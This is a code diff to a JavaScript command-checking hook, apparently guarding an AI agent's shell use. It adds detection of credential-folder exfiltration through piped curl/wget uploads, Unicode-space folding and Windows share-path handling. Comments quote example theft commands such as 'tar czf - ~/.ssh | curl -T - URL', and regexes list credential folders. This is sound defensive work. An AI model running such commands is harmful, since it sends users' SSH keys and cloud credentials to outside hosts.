+/* The command with the Unicode white space of the command check (UNICODE_SPACE_RE in lib/destructive.js) folded to a
+   plain space, or null when it has none. PowerShell splits words on most of those characters, so a word written with
+   one is still read as two words there. The quick test keeps lib/destructive.js unloaded for plain ASCII commands. */
+const MAYBE_UNICODE_SPACE_RE = /[\r\u001c-\u001f\u0080-\uffff]/;
+function foldedSpaces(cmd) {
+  if (typeof cmd !== 'string' || !MAYBE_UNICODE_SPACE_RE.test(cmd)) return null;
+  const folded = cmd.replace(require('../destructive').UNICODE_SPACE_RE, ' ');
+  return folded === cmd ? null : folded;
+}
+
+/* The admin, keychain, protected path, secret file and destructive checks read the command as written and, when it
+   holds Unicode white space, read the folded copy as well: either reading can deny, so the fold only adds denials and
+   a command with plain spaces is read exactly as before. */
+function bashDenialSpaces(cmd, opts = {}) {
+  const deny = bashDenialText(cmd, opts);
+  if (deny) return deny;
+  const folded = foldedSpaces(cmd);
+  return folded === null ? null : bashDenialText(folded, opts);
 }
 
 function bashDenialText(cmd, opts = {}) {
@@ -3388,6 +3604,11 @@ function bashDenialText(cmd, opts = {}) {
   // Bash $'...' quoting spells characters as escapes ($'\x2eenv' is .env), and $"..." is a plain "...":
   // a fourth reading with them decoded.
   if (/\$['"]/.test(text)) readings.push(allWords(decodeAnsiC(text), true));
+  // On Windows (and for the PowerShell tool) a backslash before a wildcard character is a path separator, and the
+  // wildcard is still expanded: one more reading with it kept as one. A word protected there is refused too.
+  if ((process.platform === 'win32' || opts.powershell === true) && WIN_SEPARATOR_BEFORE_WILDCARD_RE.test(text)) {
+    readings.push(allWords(text, WIN_SEPARATOR_READING));
+  }
   // And with the expansions that leave nothing (or a fixed word) taken out, the cmd variable units taken out, and cmd.exe's carets removed
   // after that (cmd expands % before it reads carets). The first two do not depend on the environment the hook sees.
   {
@@ -4825,8 +5046,21 @@ function gitObjectDenial(text, opts) {
 // Commands that change the directory the rest of the command runs in.
 const CD_CMDS = new Set(['cd', 'chdir', 'pushd', 'sl', 'set-location', 'push-location']);
 // Interpreters and shells whose code argument can name a file inside quotes or brackets.
-const CODE_CMDS_RE = /^(?:python[0-9.]*|py|node|nodejs|deno|bun|ruby|perl|php|lua|osascript|pwsh|powershell|bash|sh|zsh|dash|ksh|fish|cmd|iex|invoke-expression)(?:\.exe)?$/;
+const CODE_CMDS_RE = /^(?:python[0-9.]*|py|node|nodejs|deno|bun|ruby|perl|php|lua|osascript|pwsh(?:-preview)?|powershell|bash|sh|zsh|dash|ksh|fish|cmd|iex|invoke-expression)(?:\.exe)?$/;
 const CD_BASES_MAX = 16;
+/* On Windows the `$` of a share name is part of the name, not a variable: the drive share of this machine (\\localhost\c$\...,
+   \\127.0.0.1\c$\..., its own name or the ::1 literal; thisMachine) and the WSL file share (\\wsl$\...), in either separator and
+   also with the one leading separator the Windows reading of an unquoted word keeps. Those `$` are taken out before a cd target
+   is checked for a variable. A drive share of another machine and any other `$` ($VAR, ${...}, $(...)) still make the target
+   one zn cannot follow. */
+const SHARE_DOLLAR_RE = /^([\\/]{1,2})(?:(wsl)\$(?=[\\/]|$)|([^\\/$`]+)([\\/])([A-Za-z])\$(?=[\\/]|$))/i;
+function withoutShareDollar(target, env) {
+  if (process.platform !== 'win32') return target;
+  return target.replace(SHARE_DOLLAR_RE, (m, lead, wsl, host, sep, drive) => {
+    if (wsl) return lead + wsl;
+    return thisMachine(host, env) ? lead + host + sep + drive : m;
+  });
+}
 
 function bareHead(h) {
   return String(h || '').replace(/^\(+/, '');
@@ -4854,7 +5088,7 @@ function cdBasesOf(readings, opts) {
       let chdir = null;
       const word = words[k].text.replace(/^[({]+/, '').toLowerCase();
       // popd returns to the place before the last cd or pushd of this command; without one it leads where zn cannot see.
-      if (word === 'popd') {
+      if (word === 'popd' || word === 'pop-location') {
         moved = true;
         if (!before) { unknown = true; continue; }
         const back = before;
@@ -4888,7 +5122,9 @@ function cdBasesOf(readings, opts) {
         continue;
       }
       const expandedTarget = t === '-' ? '-' : expandEnv(expandHome(t, home), env).text;
-      if (expandedTarget === '-' || /[$`*?[{]/.test(expandedTarget)) { unknown = true; continue; }
+      // The $ of a local share name (c$ of \\localhost\c$, wsl$ of \\wsl$) is part of the name (withoutShareDollar): such a cd is
+      // followed, so the place it leads to is judged. Any other $ is a folder zn cannot follow.
+      if (expandedTarget === '-' || /[$`*?[{]/.test(withoutShareDollar(expandedTarget, env))) { unknown = true; continue; }
       // A Windows spelling (/c/x, //c/x) is mapped to the drive form first. One that names no drive is a folder zn cannot follow.
       const spelledTarget = winSpelled(expandedTarget);
       if (spelledTarget.unresolved) { unknown = true; continue; }
@@ -5256,16 +5492,277 @@ function braceOverRequest(cmd) {
   return { urls: [], parts: [{ where: 'code', text: 'a command whose brace lists make too many words for zn to check' }, { where: 'code', text: String(cmd) }] };
 }
 
+/* The folder of credential files (~/.ssh, ~/.aws, ...) that a word names, as the label to show, or '' (the folder itself, or a path in it). */
+const CREDENTIAL_FOLDER_RE = /^(?:~|\$\{?HOME\}?|\/home\/[^/]+|\/Users\/[^/]+|\/root)\/(\.ssh|\.aws|\.gnupg|\.kube|\.docker|\.azure|\.config\/gh|\.config\/gcloud)(?:\/|$)/;
+function credentialFolderOf(word) {
+  let w = String(word);
+  const home = os.homedir();
+  if (home && w.startsWith(home + '/')) w = '~' + w.slice(home.length);
+  const m = CREDENTIAL_FOLDER_RE.exec(w);
+  return m ? '~/' + m[1] : '';
+}
+// The names of those folders as a segment of a relative path (.ssh, x/.aws/config).
+const CREDENTIAL_FOLDER_SEG_RE = /(?:^|\/)(\.ssh|\.aws|\.gnupg|\.kube|\.docker|\.azure|\.config\/gh|\.config\/gcloud)(?:\/|$)/;
+// A folder that holds every folder of credential files: the home folder, the folder of all home folders, and the root.
+const HOME_HOLDER_RE = /^(?:~|\/home(?:\/[^/]+)?|\/Users(?:\/[^/]+)?|\/root|\/)$/;
+const HOME_LABEL = 'the home folder';
+// The places a line may be in after its cd and pushd commands, kept at most.
+const FOLDER_BASES_MAX = 16;
+const LONG_DIRECTORY_RE = /^--dir(?:e(?:c(?:t(?:o(?:r(?:y)?)?)?)?)?)?(?:=|$)/;
+/* A word that names a place on its own: an absolute path, ~ or $HOME (with or without a path after it). */
+function isRootedWord(w) {
+  const home = os.homedir();
+  return /^(?:\/|~(?:\/|$)|\$(?:HOME|\{HOME\})(?:\/|$))/.test(w) || Boolean(home && home !== '/' && (w === home || w.startsWith(home + '/')));
+}
+/* A path as the shell reaches it, for the folder checks: the home folder ($HOME, ${HOME} or its real path) written as ~, ./
+   and ../ segments resolved (../ above ~ is the folder of all home folders), trailing slashes dropped. Case is kept. */
+function folderPathOf(p) {
+  let s = String(p);
+  const home = os.homedir();
+  if (home && home !== '/' && (s === home || s.startsWith(home + '/'))) s = '~' + s.slice(home.length);
+  s = s.replace(/^\$(?:HOME|\{HOME\})(?=\/|$)/, '~');
+  let root = s.startsWith('/') ? '/' : (s === '~' || s.startsWith('~/') ? '~' : '');
+  const out = [];
+  for (const seg of (root === '~' ? s.slice(1) : s).split('/')) {
+    if (seg === '' || seg === '.') continue;
+    if (seg === '..') {
+      if (out.length && out[out.length - 1] !== '..') out.pop();
+      else if (root === '~') { root = '/'; out.push('home'); }
+      else if (!root) out.push('..');
+      continue;
+    }
+    out.push(seg);
+  }
+  if (root === '~') return out.length ? '~/' + out.join('/') : '~';
+  if (root === '/') return '/' + out.join('/');
+  return out.join('/') || '.';
+}
+/* What an upload source names: a folder of credential files (its label), the home folder or a folder that holds it, or ''. */
+function credentialOrHomeOf(p) {
+  return credentialFolderOf(p) || (HOME_HOLDER_RE.test(p) ? HOME_LABEL : '');
+}
+/* The first credential folder one simple command names: a word that names it or the home folder (or a folder that holds it),
+   or a word relative to the folder an option like tar -C / --directory changes to (tar -C /home/me -czf - .ssh,
+   tar --directory=/home/me/.ssh -czf - ., tar -cvzC ~ .ssh), or relative to a place an earlier cd or pushd on the line
+   may have led to (`place`: {bases, unknown}). '' when none. */
+function credentialFolderOfCommand(words, place) {
+  // The agent's own folder (when the hook knows it) stays a place the line may be in: a cd before may have failed.
+  const lineBases = !place ? [] : place.cwd && !place.bases.includes(place.cwd) ? place.bases.concat([place.cwd]) : place.bases;
+  const unknown = Boolean(place && place.unknown);
+  let bases = lineBases;
+  let tar = false;
+  for (const w of words) if (/^(?:.*\/)?g?tar$/.test(String(w))) { tar = true; break; }
+  for (let i = 0; i < words.length; i++) {
+    const w = String(words[i]);
+    let dir = null;
+    if (w === '-C' || (LONG_DIRECTORY_RE.test(w) && w.indexOf('=') < 0)) dir = i + 1 < words.length ? String(words[++i]) : '';
+    else if (LONG_DIRECTORY_RE.test(w)) dir = w.slice(w.indexOf('=') + 1);
+    else if (w.length > 2 && w.startsWith('-C') && w[2] !== '-') dir = w.slice(2);
+    else if (tar && /^-[A-Za-z]{2,}$/.test(w)) {
+      // In a group of short options the first one that takes a value takes the rest of the word, or else the next word.
+      const at = w.slice(1).search(/[bCfFgHIKLNTVX]/);
+      if (at >= 0 && w[at + 1] === 'C') dir = at + 2 < w.length ? w.slice(at + 2) : (i + 1 < words.length ? String(words[++i]) : '');
+    }
+    if (dir !== null) {
+      const d = dir.replace(/\/+$/, '') || '/';
+      bases = isRootedWord(d) ? [folderPathOf(d)] : lineBases.map((b) => folderPathOf(b + '/' + d));
+      for (const b of bases) { const f = credentialFolderOf(b); if (f) return f; }
+      const m = unknown && !isRootedWord(d) ? CREDENTIAL_FOLDER_SEG_RE.exec(d) : null;
+      if (m) return '~/' + m[1];
+      continue;
+    }
+    if (w[0] === '-') continue;
+    if (isRootedWord(w)) {
+      const f = credentialOrHomeOf(folderPathOf(w));
+      if (f) return f;
+      continue;
+    }
+    if (w[0] === '$') continue;
+    for (const b of bases) { const f = credentialOrHomeOf(folderPathOf(b + '/' + w)); if (f) return f; }
+    const m = unknown ? CREDENTIAL_FOLDER_SEG_RE.exec(w) : null;
+    if (m) return '~/' + m[1];
+  }
+  return '';
+}
+// The words in front of a cd that do not change what it does.
+const FOLDER_CHANGE_LEAD = new Set(['{', '(', '!', 'time', '-p', 'then', 'do', 'else', 'elif', 'if', 'while', 'until', 'builtin', 'command']);
+/* The folder a cd, chdir, pushd or popd moves to: { target } with the word, target null when it goes back to a place named
+   before (cd -, popd, a bare pushd, pushd +N), or null when the command is not one of those. */
+function folderChangeOf(words) {
+  let i = 0;
+  while (i < words.length && FOLDER_CHANGE_LEAD.has(String(words[i]))) i++;
+  const head = String(words[i] || '').replace(/^.*\//, '');
+  if (!/^(?:cd|chdir|pushd|popd)$/.test(head)) return null;
+  if (head === 'popd') return { target: null };
+  for (let j = i + 1; j < words.length; j++) {
+    const a = String(words[j]);
+    if (a === '--') return { target: j + 1 < words.length ? String(words[j + 1]) : (head === 'pushd' ? null : '~') };
+    if (a === '-') return { target: null };
+    if (/^[-+]/.test(a)) continue;
+    return { target: a };
+  }
+  return { target: head === 'pushd' ? null : '~' };
+}
+/* Records a cd or pushd in `place` ({bases, unknown}): every place the line may now be in is kept (a cd that fails leaves the
+   line where it was, and a cd in a subshell is counted for the rest of the line too). A target zn cannot follow ($DIR, a
+   pattern, ../ from the agent's folder) sets unknown. Returns the credential folder the new place is in, or ''. */
+function moveFolder(place, change) {
+  const t = change.target;
+  if (t === null) return '';
+  if (/[`*?[]/.test(t) || /\$(?!(?:HOME|\{HOME\})(?:\/|$))/.test(t)) { place.unknown = true; return ''; }
+  let next;
+  if (isRootedWord(t)) next = [folderPathOf(t)];
+  else if (place.bases.length) next = place.bases.map((b) => folderPathOf(b + '/' + t));
+  else {
+    // From the agent's own folder when the hook does not know it: cd .ssh is read as the one in the home folder.
+    const m = CREDENTIAL_FOLDER_SEG_RE.exec(t);
+    if (/^\.\.(?:\/|$)/.test(t)) place.unknown = true;
+    next = m ? [folderPathOf('~/' + t.slice(m.index + (t[m.index] === '/' ? 1 : 0)))] : [];
+  }
+  // When it does know it, the target is also read from there (cd .ssh with the agent in the home folder).
+  if (place.cwd && !isRootedWord(t)) next = next.concat([folderPathOf(place.cwd + '/' + t)]);
+  for (const n of next) if (!place.bases.includes(n)) place.bases.push(n);
+  if (place.bases.length > FOLDER_BASES_MAX) { place.bases.length = FOLDER_BASES_MAX; place.unknown = true; }
+  for (const n of next) { const f = credentialFolderOf(n); if (f) return f; }
+  return '';
+}
+const GROUP_DEPTH_MAX = 64;
+/* The agent's folder as the folder checks write it (~ for the home folder), or '' when the hook did not pass an absolute one.
+   Windows folders count too: a drive letter (C:/Users/me, with either slash), a share (//server/share) or either behind the
+   long-path prefix. They are compared with the home folder without regard to case, and a drive letter outside it is dropped,
+   the way the folder checks write paths (C:/Users/other/.ssh is read as /Users/other/.ssh). */
+function windowsFolderOf(p) {
+  const s = p.replace(/\\/g, '/');
+  const m = /^\/\/[?.]\/(UNC\/)?(.*)$/i.exec(s);
+  if (!m) return s;
+  return m[1] ? '//' + m[2] : m[2];
+}
+function agentFolderOf(opts) {
+  let c = typeof opts.cwd === 'string' ? windowsFolderOf(opts.cwd) : '';
+  const drive = /^[A-Za-z]:\//.test(c);
+  const windows = drive || c.startsWith('//');
+  if (!c.startsWith('/') && !drive) return '';
+  const home = typeof opts.home === 'string' ? windowsFolderOf(opts.home).replace(/\/+$/, '') : '';
+  const same = (a, b) => (windows ? a.toLowerCase() === b.toLowerCase() : a === b);
+  if (home && (same(c, home) || same(c.slice(0, home.length + 1), home + '/'))) c = '~' + c.slice(home.length);
+  else if (drive) c = c.slice(2);
+  return folderPathOf(c);
+}
+// An if, while, until, for or select block is one stage of a pipe, like a { } group: what is piped into it reaches every
+// command of its body (tar czf - ~/.ssh | while read -r f; do curl -T - URL; done), and its fi or done closes it.
+const EGRESS_BLOCK_OPEN = new Set(['if', 'while', 'until', 'for', 'select']);
+const EGRESS_BLOCK_CLOSE = new Set(['fi', 'done']);
+const EGRESS_BLOCK_LEADERS = new Set(['then', 'do', 'else', 'elif', '{', '!', 'time', 'if', 'while', 'until']);
+/* The names under which a program reads its standard input as a file. */
+const STDIN_FILE_NAMES = new Set(['-', '/dev/stdin', '/dev/fd/0', '/proc/self/fd/0']);
+/* curl options that can read their value from a file, and the short spellings of them. upload-file names the file itself
+   ('.' is standard input too); form takes name=@file or name=<file (then ;type=...); the others take @file or name@file. */
+const CURL_STDIN_LONG = new Set(['upload-file', 'data', 'data-ascii', 'data-binary', 'data-raw', 'data-urlencode', 'json', 'form', 'url-query', 'variable']);
+const CURL_STDIN_SHORT = { T: 'upload-file', d: 'data', F: 'form' };
+function curlValueReadsStdin(name, value) {
+  const v = String(value === undefined ? '' : value);
+  let file = null;
+  if (name === 'upload-file') file = v === '.' ? '-' : v;
+  else if (name === 'form') {
+    const m = /^[^=]*=[@<](.*)$/.exec(v);
+    if (m) file = m[1].startsWith('"') ? m[1].slice(1).split('"')[0] : m[1].split(';')[0];
+  } else if (v.indexOf('@') >= 0) file = v.slice(v.indexOf('@') + 1);
+  return file !== null && STDIN_FILE_NAMES.has(file);
+}
+/* Whether the words of a curl command send a body read from standard input: -T -, -T-, --upload-file -, -d @-, -d@-,
+   --data-ascii @-, --data-urlencode name@-, --json @-, -F f=@-, -F 'f=<-', and the same with /dev/stdin. Short options are
+   read as curl reads them: several in one word (-sST-), the value glued to the option or in the next word. */
+function curlSendsStdin(args) {
+  for (let i = 0; i < args.length; i++) {
+    const a = String(args[i]);
+    if (a === '--') break;
+    if (a.startsWith('--')) {
+      const eq = a.indexOf('=');
+      const name = (eq > 0 ? a.slice(2, eq) : a.slice(2)).toLowerCase();
+      const takes = CURL_STDIN_LONG.has(name) || Object.prototype.hasOwnProperty.call(CURL_OPTIONS.long, name) || CURL_OPTIONS.skip.has(name);
+      if (!takes) continue;
+      const value = eq > 0 ? a.slice(eq + 1) : args[++i];
+      if (CURL_STDIN_LONG.has(name) && curlValueReadsStdin(name, value)) return true;
+      continue;
+    }
+    if (a[0] !== '-' || a.length < 2) continue;
+    for (let j = 1; j < a.length; j++) {
+      const c = a[j];
+      const own = Object.prototype.hasOwnProperty.call(CURL_STDIN_SHORT, c);
+      if (!own && !Object.prototype.hasOwnProperty.call(CURL_OPTIONS.short, c) && !CURL_OPTIONS.shortSkip.has(c)) continue;
+      const value = j + 1 < a.length ? a.slice(j + 1) : args[++i];
+      if (own && curlValueReadsStdin(CURL_STDIN_SHORT[c], value)) return true;
+      break;
+    }
+  }
+  return false;
+}
+/* The same for wget: --post-file and --body-file name the file the body is read from. */
+function wgetSendsStdin(args) {
+  for (let i = 0; i < args.length; i++) {
+    const a = String(args[i]);
+    if (a === '--') break;
+    const m = /^--(post-file|body-file)(?:=(.*))?$/.exec(a);
+    if (!m) continue;
+    const value = m[2] !== undefined ? m[2] : args[++i];
+    if (STDIN_FILE_NAMES.has(String(value === undefined ? '' : value))) return true;
+  }
+  return false;
+}
+
 // One reading of the command text: the requests it makes go to `found`. `raw` is the command as written (for heredocs).
 function egressCollectText(raw, text, opts, depth, found) {
   const vars = shellVars.newScope();
   egressPowerShell(text, opts.powershell === true, found);
   let rest = text;
   let guard = 0;
+  let pipeFolder = ''; // the first credential folder the commands piped into the one being read take files from
+  const groups = []; // the open groups ( ... ) and { ... }: the folder each reads, and the one piped into it
+  let tooDeep = 0; // the open groups past the depth limit
+  let closedGroup = ''; // the folder the group a ")" just closed read: a pipe right after it carries it
+  // Where the cd and pushd commands met so far may have led, and the agent's own folder the line starts in.
+  const place = { bases: [], unknown: false, cwd: agentFolderOf(opts) };
+  let lineNamed = ''; // the first credential folder (or home folder) a command earlier on the line named
+  let fedByPipe = false; // the command being read has a pipe as its standard input
   while (rest.length && guard++ < SIMPLE_COMMANDS_MAX) {
     const scan = scanFirstCommand(rest, false);
     let op = scan.operator;
     if ((op === '&' || op === '|') && rest[scan.end + 1] === op) op += op;
+    // |& is a pipe that also carries standard error: the & belongs to the operator, not to the next command.
+    const pipeAmp = op === '|' && rest[scan.end + 1] === '&';
+    const scanWords = scan.words.map((w) => w.text);
+    // A group is one stage of the pipe: a "(" or a "{" word opens one, a ")" or a "}" word closes it, and a pipe after it
+    // carries what any command inside it read ({ tar czf - ~/.ssh; } | curl -T - URL).
+    const inGroup = groups.length ? groups[groups.length - 1] : null;
+    const pipedIn = pipeFolder || (inGroup ? inGroup.piped : '');
+    const fed = fedByPipe || Boolean(inGroup && inGroup.fed);
+    // An upload fed by a pipe after a credential folder (or the home folder) was named earlier on the line asks, whatever
+    // stands between them (time { ...; }, if ...; fi, for ...; done, a cd before the archive).
+    const askFolder = pipedIn || (fed ? lineNamed : '');
+    const change = folderChangeOf(scanWords);
+    const here = change ? moveFolder(place, change) : credentialFolderOfCommand(scanWords, place);
+    let carried = here || closedGroup;
+    closedGroup = '';
+    let opens = 0;
+    while (scanWords[opens] === '{') opens++;
+    if (op === '(' && !scan.substitution) opens++;
+    for (let i = 0; i < scanWords.length; i++) {
+      if ((i === 0 || EGRESS_BLOCK_LEADERS.has(scanWords[i - 1])) && EGRESS_BLOCK_OPEN.has(scanWords[i])) opens++;
+    }
+    // Groups nested deeper than GROUP_DEPTH_MAX are counted, and read as part of the innermost one kept.
+    for (let n = 0; n < opens; n++) { if (groups.length < GROUP_DEPTH_MAX) groups.push({ read: '', piped: pipedIn, fed }); else tooDeep++; }
+    if (groups.length && !groups[groups.length - 1].read) groups[groups.length - 1].read = here;
+    const closesBrace = (scanWords[0] === '}' || EGRESS_BLOCK_CLOSE.has(scanWords[0])) && groups.length > 0;
+    if (closesBrace || (op === ')' && !scan.substitution && groups.length > 0)) {
+      const g = tooDeep > 0 ? groups[groups.length - 1] : groups.pop();
+      if (tooDeep > 0) tooDeep--;
+      else if (groups.length && !groups[groups.length - 1].read) groups[groups.length - 1].read = g.read;
+      // What was piped into the group may come out of it again (cat x | { gzip; } | curl -T - URL).
+      if (closesBrace) carried = carried || g.read || g.piped; else closedGroup = g.read || g.piped;
+    }
+    pipeFolder = op === '|' ? pipeFolder || carried : (op === '(' ? pipeFolder : '');
+    fedByPipe = op === '|' ? true : (op === '(' ? fedByPipe : false);
+    lineNamed = lineNamed || here;
     // Literal variables assigned earlier on the line are filled in (X=curl; $X ...). A variable an assignment may not have
     // changed (after &&, in an if, ...) holds each of its values: every reading is looked at.
     const readings = shellVars.applyVariants(vars, scan.words.map((w) => w.text), op, 0);
@@ -5323,12 +5820,15 @@ function egressCollectText(raw, text, opts, depth, found) {
         if (EGRESS_INTERPRETER_RE.test(prog)) egressInterpreter(words, k, raw, found);
         // In the PowerShell tool, curl and wget are Invoke-WebRequest, read above; curl.exe is the real program.
         else if (!(opts.powershell === true && !/\.exe$/i.test(words[k].text))) {
-          const r = egressOptions(words.slice(k + 1).map((w) => w.text), prog === 'curl' ? CURL_OPTIONS : WGET_OPTIONS);
+          const args = words.slice(k + 1).map((w) => w.text);
+          const r = egressOptions(args, prog === 'curl' ? CURL_OPTIONS : WGET_OPTIONS);
+          // A body read from standard input of a pipe that starts with a credential folder (tar czf - ~/.ssh | curl -T - URL, { tar czf - ~/.ssh; } | curl -T - URL).
+          if (askFolder && (prog === 'curl' ? curlSendsStdin(args) : wgetSendsStdin(args))) r.parts.push({ where: 'body', text: '', credentialFolder: askFolder });
           if (r.parts.length) found.push(r);
         }
       }
     }
-    rest = rest.slice(scan.end + 1);
+    rest = rest.slice(scan.end + (pipeAmp ? 2 : 1));
   }
   if (depth >= SHELL_CODE_DEPTH) return;
   // sh -c "curl ...": the code of a shell inside the command is a command of its own.
@@ -5374,7 +5874,7 @@ function egressResult(found, allowOrFn) {
   for (const r of found) {
     const hosts = r.urls.map(egressHostOf);
     if (hosts.length && hosts.every((h) => egressHostAllowed(h, allow))) continue;
-    out.push({ hosts: [...new Set(hosts.filter(Boolean))], parts: r.parts.map((p) => ({ where: p.where, text: egressStripEnv(p.text) })) });
+    out.push({ hosts: [...new Set(hosts.filter(Boolean))], parts: r.parts.map((p) => (p.credentialFolder ? { where: p.where, text: '', credentialFolder: p.credentialFolder } : { where: p.where, text: egressStripEnv(p.text) })) });
   }
   return out;
 }
@@ -5388,6 +5888,15 @@ function egressResult(found, allowOrFn) {
  */
 function egressParts(cmd, opts = {}) {
   const raw = String(cmd || '');
+  const parts = egressPartsRead(raw, opts);
+  // The same added reading as bashDenialOf: with Unicode white space, the folded copy is read as well.
+  const folded = foldedSpaces(raw);
+  if (folded === null) return parts;
+  const seen = new Set(parts.map((p) => JSON.stringify(p)));
+  return parts.concat(egressPartsRead(folded, opts).filter((p) => !seen.has(JSON.stringify(p))));
+}
+
+function egressPartsRead(raw, opts) {
   if (!raw || raw.length > SHELL_SCAN_CAP) return [];
   if (!/curl|wget|invoke-|iwr|irm|python|py\b|node|deno|bun|https?:\/\/|\$|`|[?*{]/i.test(raw)) return [];
   return egressResult(egressCollect(raw, Object.assign({}, opts), 0), opts.allow);
@@ -5404,9 +5913,15 @@ function egressDecode(text) {
     try { return decodeURIComponent(seq); } catch (e) { return seq; }
   });
 }
+// "Authorization:Bearer-<token>": a scheme name joined to its value by a dash, underscore, colon or equals sign (a brace word cannot
+// hold a space) reads as the scheme and a space, so a token written that way is still found.
+const EGRESS_GLUED_SCHEME_RE = /\b(bearer|basic|token|digest)[-_:=](?=\S)/gi;
 function egressDecodedCopies(text) {
-  if (typeof text !== 'string' || text.indexOf('%') < 0) return [];
+  if (typeof text !== 'string') return [];
+  const glued = text.replace(EGRESS_GLUED_SCHEME_RE, '$1 ');
+  if (text.indexOf('%') < 0) return glued !== text ? [glued] : [];
   const out = new Set();
+  if (glued !== text) out.add(glued);
   const once = egressDecode(text);
   out.add(once);
   if (text.indexOf('+') >= 0) out.add(egressDecode(text.replace(/\+/g, ' ')));
